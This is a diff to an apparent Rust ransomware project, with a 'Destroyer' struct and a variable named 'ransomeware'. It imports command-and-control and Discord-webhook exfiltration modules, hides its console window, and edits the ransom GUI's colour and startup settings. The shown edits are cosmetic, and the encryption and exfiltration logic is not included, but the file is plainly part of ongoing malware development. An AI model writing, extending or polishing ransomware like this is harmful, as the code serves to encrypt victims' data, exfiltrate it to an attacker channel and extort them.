@@ -1,11 +1,11 @@
 #![windows_subsystem = "windows"]
+
 mod c2;
 mod pkg;
 
 use crate::c2::c2_manager::{C2, ExfilPayload};
 use crate::c2::discord::{DiscordWebhook , DiscordChannel};
 use crate::c2::fallback::Fallback;
-use crate::gui::window::GuiWindow;
 
 use std::path::{Path, PathBuf};
 use std::time::Duration;
@@ -88,11 +88,10 @@ impl Destroyer {
 
 
         // self.send_to_c2();
-        let gui = GuiWindow::new(
+        let gui = gui::window::GUI_window::new(
             self.exfil_payload.machine_identifier.clone(),
-            Color32::from_rgb(255, 40, 40),
+            Color32::from_rgb(255, 182, 193)
         );
-        gui.play_music();
         gui.build_gui();
 
     }
@@ -141,6 +140,11 @@ impl Destroyer {
 
 }
 fn main() {
+    #[cfg(windows)]
+    unsafe {
+        std::env::set_var("WGPU_BACKEND", "dx12");
+    }
+
     let ransomeware = Destroyer::new(
         rsa_public_key(),
         "test".to_string(),
